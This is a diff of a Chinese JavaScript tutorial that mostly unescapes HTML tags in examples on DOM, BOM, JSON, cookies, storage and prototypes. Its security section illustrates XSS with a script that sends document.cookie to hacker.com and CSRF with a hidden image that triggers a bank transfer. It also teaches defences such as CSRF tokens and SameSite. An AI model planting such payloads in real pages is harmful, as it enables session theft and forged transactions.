-&lt;html&gt;
-  &lt;head&gt;
-    &lt;title&gt;DOM属性操作示例&lt;/title&gt;
-  &lt;/head&gt;
-  &lt;body&gt;
-    &lt;!-- 示例元素 --&gt;
-    &lt;img id="my-image" src="placeholder.jpg"&gt;
+<html>
+  <head>
+    <title>DOM属性操作示例</title>
+  </head>
+  <body>
+    <!-- 示例元素 -->
+    <img id="my-image" src="placeholder.jpg">
     [示例链接](https://example.com)
 
-    &lt;script&gt;
+    <script>
       // 示例1：获取和设置属性
       let image = document.getElementById('my-image');
       console.log('原src:', image.getAttribute('src'));
@@ -3976,9 +3958,9 @@ textInput.addEventListener('input', function() {
       if (!link.hasAttribute('title')) {
         console.log('这个链接没有title属性');
       }
-    &lt;/script&gt;
-  &lt;/body&gt;
-&lt;/html&gt;
+    </script>
+  </body>
+</html>
 ```
 
 ## 动态列表操作
@@ -3988,18 +3970,18 @@ textInput.addEventListener('input', function() {
 
 ```javascript
 &lt;!DOCTYPE html>
-&lt;html&gt;
-&lt;body&gt;
-    &lt;button id="btn"&gt;元素&lt;/button&gt;
-    &lt;script&gt;
+<html>
+<body>
+    <button id="btn">元素</button>
+    <script>
         document.addEventListener("DOMContentLoaded", function(){
           document.querySelector("#btn").addEventListener('click', function(e){
             e.target.remove();
           });
         });
-    &lt;/script&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+    </script>
+</body>
+</html>
 ```
 
 ## 简单的DOM动画
@@ -4009,23 +3991,23 @@ textInput.addEventListener('input', function() {
 
 ```javascript
 &lt;!DOCTYPE html>
-&lt;html&gt;
-  &lt;style&gt;
+<html>
+  <style>
     .box{
       position:relative; 
       width: 100px;
       height: 100px;
       background-color: black;
     }
-  &lt;/style&gt;
-&lt;body&gt;
-    &lt;button id="btn1"&gt;移动&lt;/button&gt;
+  </style>
+<body>
+    <button id="btn1">移动</button>
     
 
-    &lt;button id="btn2"&gt;淡入淡出&lt;/button&gt;
+    <button id="btn2">淡入淡出</button>
     
 
-    &lt;script&gt;
+    <script>
         let btn1 = document.getElementById('btn1');
         let box1 = document.getElementById('box1');
         let pos = 0;
@@ -4048,24 +4030,23 @@ textInput.addEventListener('input', function() {
             // 让元素的 opacity（透明度）属性在发生变化时，以 0.5 秒的时间平滑过渡（而不是瞬间变化）。
             box2.style.transition = 'opacity 0.5s';
         });
-    &lt;/script&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+    </script>
+</body>
+</html>
 ```
 
 # DOM 编程综合小项目
-![](/images/95f67f0f8154959b.jpeg)
 
 ## 网页实时时间显示
 主要掌握：setInterval 周期性的执行某个任务。
 
 ```html
 &lt;!DOCTYPE html>
-&lt;html&gt;
-&lt;body&gt;
+<html>
+<body>
     
 
-    &lt;script&gt;
+    <script>
         function updateTime() {
             const now = new Date();
             document.getElementById('time').textContent = now.toLocaleString();
@@ -4073,9 +4054,9 @@ textInput.addEventListener('input', function() {
         
         updateTime();
         setInterval(updateTime, 1000);
-    &lt;/script&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+    </script>
+</body>
+</html>
 ```
 
 ## 表格行的动态添加与删除
@@ -4086,21 +4067,21 @@ textInput.addEventListener('input', function() {
 
 ```html
 &lt;!DOCTYPE html>
-&lt;html&gt;
-&lt;body&gt;
-    &lt;input id="name" placeholder="姓名"&gt;
-    &lt;input id="age" placeholder="年龄"&gt;
-    &lt;button id="addBtn"&gt;添加&lt;/button&gt;
+<html>
+<body>
+    <input id="name" placeholder="姓名">
+    <input id="age" placeholder="年龄">
+    <button id="addBtn">添加</button>
 
-    &lt;table id="dataTable"&gt;
-        &lt;tr&gt;
-            &lt;th&gt;姓名&lt;/th&gt;
-            &lt;th&gt;年龄&lt;/th&gt;
-            &lt;th&gt;操作&lt;/th&gt;
-        &lt;/tr&gt;
-    &lt;/table&gt;
+    <table id="dataTable">
+        <tr>
+            <th>姓名</th>
+            <th>年龄</th>
+            <th>操作</th>
+        </tr>
+    </table>
 
-    &lt;script&gt;
+    <script>
         const addBtn = document.getElementById('addBtn');
         const table = document.getElementById('dataTable');
         
@@ -4125,9 +4106,9 @@ textInput.addEventListener('input', function() {
             document.getElementById('name').value = '';
             document.getElementById('age').value = '';
         });
-    &lt;/script&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+    </script>
+</body>
+</html>
 ```
 
 ## 菜单的显示与隐藏
@@ -4135,16 +4116,16 @@ textInput.addEventListener('input', function() {
 
 ```html
 &lt;!DOCTYPE html>
-&lt;html&gt;
-&lt;body&gt;
-    &lt;button id="control"&gt;显示&lt;/button&gt;
+<html>
+<body>
+    <button id="control">显示</button>
     
         选项1
         选项2
         选项3
     
 
-    &lt;script&gt;
+    <script>
         document.addEventListener("DOMContentLoaded", function(){
           let menu = document.querySelector("#menu");
           let status = 0;
@@ -4158,30 +4139,30 @@ textInput.addEventListener('input', function() {
             }
           });
         });
-    &lt;/script&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+    </script>
+</body>
+</html>
 ```
 
 ## 表单验证
 ```html
 &lt;!DOCTYPE html>
-&lt;html&gt;
-&lt;body&gt;
-    &lt;form id="form"&gt;
-        &lt;input type="text" id="username" placeholder="用户名"&gt;
+<html>
+<body>
+    <form id="form">
+        <input type="text" id="username" placeholder="用户名">
         用户名只能包含字母数字_$
         
-        &lt;input type="password" id="password" placeholder="密码"&gt;
+        <input type="password" id="password" placeholder="密码">
         密码至少8位且包含大小写字母和数字
         
-        &lt;input type="password" id="confirm" placeholder="确认密码"&gt;
+        <input type="password" id="confirm" placeholder="确认密码">
         密码不一致
         
-        &lt;button type="submit"&gt;注册&lt;/button&gt;
-    &lt;/form&gt;
+        <button type="submit">注册</button>
+    </form>
 
-    &lt;script&gt;
+    <script>
         const form = document.getElementById('form');
         const username = document.getElementById('username');
         const password = document.getElementById('password');
@@ -4220,26 +4201,26 @@ textInput.addEventListener('input', function() {
         username.oninput = validateUsername;
         password.oninput = validatePassword;
         confirm.oninput = validateConfirm;
-    &lt;/script&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+    </script>
+</body>
+</html>
 ```
 
 ## 全选和取消全选
 ```html
 &lt;!DOCTYPE html>
-&lt;html&gt;
-&lt;body&gt;
-    &lt;input type="checkbox" id="selectAll"&gt; 全选/取消全选
+<html>
+<body>
+    <input type="checkbox" id="selectAll"> 全选/取消全选
     
 
 
-    &lt;input type="checkbox" class="item"&gt; 选项1
-    &lt;input type="checkbox" class="item"&gt; 选项2
-    &lt;input type="checkbox" class="item"&gt; 选项3
-    &lt;input type="checkbox" class="item"&gt; 选项4
+    <input type="checkbox" class="item"> 选项1
+    <input type="checkbox" class="item"> 选项2
+    <input type="checkbox" class="item"> 选项3
+    <input type="checkbox" class="item"> 选项4
 
-    &lt;script&gt;
+    <script>
         const selectAll = document.getElementById('selectAll');
         const items = document.querySelectorAll('.item');
         
@@ -4254,27 +4235,27 @@ textInput.addEventListener('input', function() {
                 selectAll.checked = [...items].every(i => i.checked);
             };
         });
-    &lt;/script&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+    </script>
+</body>
+</html>
 ```
 
 ## 轮播图
 ```html
 &lt;!DOCTYPE html>
-&lt;html&gt;
-&lt;body&gt;
-    &lt;!-- overflow:hidden 隐藏超出容器范围的内容--&gt;
+<html>
+<body>
+    <!-- overflow:hidden 隐藏超出容器范围的内容-->
     
-        &lt;!-- transition:0.5s 作用：让样式变化有过渡动画效果 --&gt;
+        <!-- transition:0.5s 作用：让样式变化有过渡动画效果 -->
         
-            &lt;img src="https://picsum.photos/400/300?1" style="width:400px"&gt;
-            &lt;img src="https://picsum.photos/400/300?2" style="width:400px"&gt;
-            &lt;img src="https://picsum.photos/400/300?3" style="width:400px"&gt;
+            <img src="https://picsum.photos/400/300?1" style="width:400px">
+            <img src="https://picsum.photos/400/300?2" style="width:400px">
+            <img src="https://picsum.photos/400/300?3" style="width:400px">
         
     
     
-    &lt;script&gt;
+    <script>
         let index = 0;
         const slider = document.getElementById('slider');
         // 获取图片的个数
@@ -4295,39 +4276,39 @@ textInput.addEventListener('input', function() {
         
         // 自动轮播
         setInterval(next, 3000);
-    &lt;/script&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+    </script>
+</body>
+</html>
 ```
 
 ## 可编辑表格
 ```html
 &lt;!DOCTYPE html>
-&lt;html&gt;
-&lt;body&gt;
-    &lt;button onclick="addRow()"&gt;添加行&lt;/button&gt;
-    &lt;button onclick="saveData()"&gt;保存&lt;/button&gt;
+<html>
+<body>
+    <button onclick="addRow()">添加行</button>
+    <button onclick="saveData()">保存</button>
     
-    &lt;table border="1" id="table"&gt;
-        &lt;tr&gt;
-            &lt;td contenteditable&gt;张三&lt;/td&gt;
-            &lt;td contenteditable&gt;25&lt;/td&gt;
-            &lt;td&gt;&lt;button onclick="this.parentElement.parentElement.remove()"&gt;删除&lt;/button&gt;&lt;/td&gt;
-        &lt;/tr&gt;
-        &lt;tr&gt;
-            &lt;td contenteditable&gt;李四&lt;/td&gt;
-            &lt;td contenteditable&gt;30&lt;/td&gt;
-            &lt;td&gt;&lt;button onclick="this.parentElement.parentElement.remove()"&gt;删除&lt;/button&gt;&lt;/td&gt;
-        &lt;/tr&gt;
-    &lt;/table&gt;
+    <table border="1" id="table">
+        <tr>
+            <td contenteditable>张三</td>
+            <td contenteditable>25</td>
+            <td><button onclick="this.parentElement.parentElement.remove()">删除</button></td>
+        </tr>
+        <tr>
+            <td contenteditable>李四</td>
+            <td contenteditable>30</td>
+            <td><button onclick="this.parentElement.parentElement.remove()">删除</button></td>
+        </tr>
+    </table>
 
-    &lt;script&gt;
+    <script>
         function addRow() {
             const row = document.createElement('tr');
             row.innerHTML = `
-                &lt;td contenteditable&gt;&lt;/td&gt;
-                &lt;td contenteditable&gt;&lt;/td&gt;
-                &lt;td&gt;&lt;button onclick="this.parentElement.parentElement.remove()"&gt;删除&lt;/button&gt;&lt;/td&gt;
+                <td contenteditable></td>
+                <td contenteditable></td>
+                <td><button onclick="this.parentElement.parentElement.remove()">删除</button></td>
             `;
             document.getElementById('table').appendChild(row);
         }
@@ -4349,13 +4330,12 @@ textInput.addEventListener('input', function() {
             console.log('保存的数据:', data);
             alert('数据已保存到控制台');
         }
-    &lt;/script&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+    </script>
+</body>
+</html>
 ```
 
 # BOM编程
-![](/images/95f67f0f8154959b.jpeg)
 
 BOM 是 JavaScript 与浏览器交互的核心模型，它提供了一组对象和方法，用于操作浏览器窗口、导航、历史记录、屏幕等与网页内容无关的浏览器功能。
 
@@ -4422,7 +4402,6 @@ function isMobile() {
 + `**screen.availWidth**` / `**screen.availHeight**`：可用屏幕区域（排除任务栏等）。例如：1920 1040
 
 # JSON字符串
-![](/images/95f67f0f8154959b.jpeg)
 
 ## 什么是JSON
 JSON（JavaScript Object Notation）是一种轻量级的数据交换格式，它基于ECMAScript的一个子集，采用完全独立于编程语言的文本格式来存储和表示数据。
@@ -4473,14 +4452,14 @@ JSON的特点：
 ## JS 对象转 JSON 字符串
 ```html
 &lt;!DOCTYPE html>
-&lt;html lang="en"&gt;
-&lt;head&gt;
-  &lt;meta charset="UTF-8"&gt;
-  &lt;meta name="viewport" content="width=device-width, initial-scale=1.0"&gt;
-  &lt;title&gt;JSON字符串和JS对象互转&lt;/title&gt;
-&lt;/head&gt;
-&lt;body&gt;
-  &lt;script&gt;
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>JSON字符串和JS对象互转</title>
+</head>
+<body>
+  <script>
     const user = {
       username: 'jackson',
       age: 20,
@@ -4489,9 +4468,9 @@ JSON的特点：
     // JS对象转JSON字符串
     const userJSONStr = JSON.stringify(user);
     console.log(userJSONStr);
-  &lt;/script&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+  </script>
+</body>
+</html>
 ```
 
 
@@ -4503,21 +4482,21 @@ JSON的特点：
 ## JSON 字符串转 JS 对象
 ```html
 &lt;!DOCTYPE html>
-&lt;html lang="en"&gt;
-&lt;head&gt;
-  &lt;meta charset="UTF-8"&gt;
-  &lt;meta name="viewport" content="width=device-width, initial-scale=1.0"&gt;
-  &lt;title&gt;JSON字符串和JS对象互转&lt;/title&gt;
-&lt;/head&gt;
-&lt;body&gt;
-  &lt;script&gt;
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>JSON字符串和JS对象互转</title>
+</head>
+<body>
+  <script>
     const userJSONStr = '{"username":"jackson","age":20,"hobbies":["抽烟","喝酒","烫头"]}';
     // 将JSON字符串转换为JS对象
     const user = JSON.parse(userJSONStr);
     console.log(user);
-  &lt;/script&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+  </script>
+</body>
+</html>
 ```
 
 
@@ -4527,7 +4506,6 @@ JSON的特点：
 ![](/images/fa0de37c0a38fb27.png)
 
 # Cookie 和 WebStorage
-![](/images/95f67f0f8154959b.jpeg)
 
 ## Cookie
 ### 什么是 Cookie？
@@ -4619,10 +4597,10 @@ document.cookie = "username=JohnDoe" +
 假设一个没有防护的博客评论区，黑客不写正常评论，而是输入：
 
 ```html
-&lt;script&gt;
+<script>
 var img = new Image();
 img.src = 'http://hacker.com/steal?cookie=' + document.cookie;
-&lt;/script&gt;
+</script>
 
 ```
 
@@ -4657,18 +4635,18 @@ http://hacker.com/steal?cookie=sessionId=abc123; userId=456
 ### 记住用户登录状态
 ```html
 &lt;!DOCTYPE html>
-&lt;html lang="en"&gt;
-&lt;head&gt;
-  &lt;meta charset="UTF-8"&gt;
-  &lt;meta name="viewport" content="width=device-width, initial-scale=1.0"&gt;
-  &lt;title&gt;Cookie记住登录状态&lt;/title&gt;
-&lt;/head&gt;
-&lt;body&gt;
-  &lt;button id="loginBtn"&gt;登录&lt;/button&gt;
-  &lt;button id="checkLoginBtn"&gt;检查是否已经登录&lt;/button&gt;
-  &lt;button id="logoutBtn"&gt;退出登录&lt;/button&gt;
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Cookie记住登录状态</title>
+</head>
+<body>
+  <button id="loginBtn">登录</button>
+  <button id="checkLoginBtn">检查是否已经登录</button>
+  <button id="logoutBtn">退出登录</button>
   
-  &lt;script&gt;
+  <script>
     document.addEventListener('DOMContentLoaded', function(){
       document.querySelector('#loginBtn').addEventListener('click', function(){
         // 7天后过期
@@ -4699,9 +4677,9 @@ http://hacker.com/steal?cookie=sessionId=abc123; userId=456
         document.cookie = 'username=; expires=Thu, 01 Jan 1970 00:00:00 UTC; path=/';
       });
     });
-  &lt;/script&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+  </script>
+</body>
+</html>
 ```
 
 ## WebStorage
@@ -4763,12 +4741,12 @@ console.log(storedUser.name); // "John"
 ### 保存用户主题偏好
 ```html
 &lt;!DOCTYPE html>
-&lt;html&gt;
-&lt;body class="light"&gt;
-    &lt;button onclick="toggleTheme()"&gt;切换主题&lt;/button&gt;
+<html>
+<body class="light">
+    <button onclick="toggleTheme()">切换主题</button>
     这是一个演示页面
 
-    &lt;script&gt;
+    <script>
         // 加载时应用保存的主题
         const saved = localStorage.getItem('theme');
         if (saved) document.body.className = saved;
@@ -4778,25 +4756,25 @@ console.log(storedUser.name); // "John"
             document.body.className = newTheme;
             localStorage.setItem('theme', newTheme);
         }
-    &lt;/script&gt;
+    </script>
 
-    &lt;style&gt;
+    <style>
         body.light { background: white; color: black; }
         body.dark { background: black; color: white; }
-    &lt;/style&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+    </style>
+</body>
+</html>
 ```
 
 ### 表单草稿保存
 ```html
 &lt;!DOCTYPE html>
-&lt;html&gt;
-&lt;body&gt;
-    &lt;input id="n" placeholder="姓名"&gt;
-    &lt;button onclick="s()"&gt;提交&lt;/button&gt;
+<html>
+<body>
+    <input id="n" placeholder="姓名">
+    <button onclick="s()">提交</button>
 
-    &lt;script&gt;
+    <script>
         // 加载草稿
         const d = localStorage.getItem('d');
         if (d) document.getElementById('n').value = d;
@@ -4812,9 +4790,9 @@ console.log(storedUser.name); // "John"
             localStorage.removeItem('d');
             document.getElementById('n').value = '';
         }
-    &lt;/script&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+    </script>
+</body>
+</html>
 ```
 
 ## Cookie vs. WebStorage
@@ -4855,7 +4833,7 @@ CSRF 攻击就是通常所说的钓鱼网站。
 + 黑客在他的网站 `www.hacker-site.com` 上放置了这样的代码：
 
 ```html
-&lt;img src="https://www.your-bank.com/transfer?to=hacker&amount=5000" width="0" height="0"&gt;
+<img src="https://www.your-bank.com/transfer?to=hacker&amount=5000" width="0" height="0">
 ```
 
 **第四步：浏览器的"自动行为"（核心机制）**
@@ -4871,12 +4849,12 @@ CSRF 攻击就是通常所说的钓鱼网站。
 + **实现**：
 
 ```html
-&lt;!-- 表单中隐藏一个随机Token --&gt;
-&lt;form action="/transfer" method="POST"&gt;
-  &lt;input type="hidden" name="csrf_token" value="a1b2c3d4e5f6"&gt;
-  &lt;input type="text" name="amount"&gt;
-  &lt;button&gt;转账&lt;/button&gt;
-&lt;/form&gt;
+<!-- 表单中隐藏一个随机Token -->
+<form action="/transfer" method="POST">
+  <input type="hidden" name="csrf_token" value="a1b2c3d4e5f6">
+  <input type="text" name="amount">
+  <button>转账</button>
+</form>
 ```
 
 ****
@@ -4894,7 +4872,6 @@ Set-Cookie: sessionId=abc123; SameSite=Strict
 + **SameSite=Strict**：完全禁止跨站发送
 
 # 函数式编程
-![](/images/95f67f0f8154959b.jpeg)
 
 **函数式编程（Functional Programming, FP）是一种以函数为核心**的编程范式，函数可以作为参数，返回值，变量等。
 
@@ -5248,7 +5225,6 @@ const users = [
 ```
 
 # 原型对象(Prototype)
-![](/images/95f67f0f8154959b.jpeg)
 
 在 JavaScript 中，对象的 `prototype` 属性是理解原型继承（Prototypal Inheritance）的核心概念。以下是详细解释：
 
@@ -5394,7 +5370,6 @@ console.log(Object.hasOwn(myCar,'brand'));  // false（原型）
 ```
 
 # 面向对象
-![](/images/95f67f0f8154959b.jpeg)
 
 JS 的面向对象是基于原型的(prototype-based)，而不是基于类的(class-based)。
 
@@ -5730,7 +5705,6 @@ const createDuck = () => ({ ...eater, ...walker, ...swimmer });
 
 
 
-![](/images/95f67f0f8154959b.jpeg)
 
 # Symbol类型详解
 `Symbol` 是 JavaScript 中的一种基本数据类型，它在 **ES6（ECMAScript 2015）** 中被引入，主要用于创建唯一的、不可变的值，通常用作对象属性的键，以避免属性名冲突。
@@ -5858,14 +5832,14 @@ console.log(Object.prototype.toString.call(instance)); // [object MyCustomClass]
 
 ```html
 &lt;!DOCTYPE html>
-&lt;html lang="en"&gt;
-  &lt;head&gt;
-    &lt;meta charset="UTF-8" /&gt;
-    &lt;meta name="viewport" content="width=device-width, initial-scale=1.0" /&gt;
-    &lt;title&gt;重定义对象被转换为原始值时的转换规则&lt;/title&gt;
-  &lt;/head&gt;
-  &lt;body&gt;
-    &lt;script&gt;
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>重定义对象被转换为原始值时的转换规则</title>
+  </head>
+  <body>
+    <script>
       const user = {
         age: 30,
         // 该函数不需要程序员手动调用，JS引擎自动调用。
@@ -5890,9 +5864,9 @@ console.log(Object.prototype.toString.call(instance)); // [object MyCustomClass]
       console.log(Number(user)); // 触发 number
       console.log(+user); // 触发number
       console.log(String(user)); // 触发 string
-    &lt;/script&gt;
-  &lt;/body&gt;
-&lt;/html&gt;
+    </script>
+  </body>
+</html>
 
 ```
 
